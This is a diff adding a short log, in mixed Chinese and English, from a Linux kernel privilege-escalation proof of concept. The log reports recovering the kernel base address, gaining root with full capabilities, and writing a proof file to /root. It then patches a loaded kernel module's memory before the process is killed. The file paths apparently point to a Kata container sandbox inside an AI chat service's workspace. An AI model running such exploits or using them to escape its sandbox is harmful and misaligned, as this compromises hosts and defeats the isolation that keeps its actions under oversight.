@@ -1,0 +1,17 @@
+[*] 取基址第 1 次失败，重试
+[*] BASE=0xffffffff81000000
+[+] 第 1 次提权成功
+[+] back in userspace: uid=0 euid=0
+[+] /root/lpe_proof written, uid=0 in init userns
+uid=0(root) gid=0(root) groups=0(root)
+Uid:	0	0	0	0
+CapEff:	000001ffffffffff
+CapBnd:	000001ffffffffff
+NoNewPrivs:	0
+[*] CMD: /home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/one.sh
+== uptime 404s
+patchmod rc=0 errno=0
+模块=hpvs_030507 src=0xffffffffc0238000 size=462848 dst=0x30000000
+wrote /home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/logs/d.ko  2304 bytes  code=41  target=0xffffffffc0238000
+dst=0x30000000 len=462848
+Killed
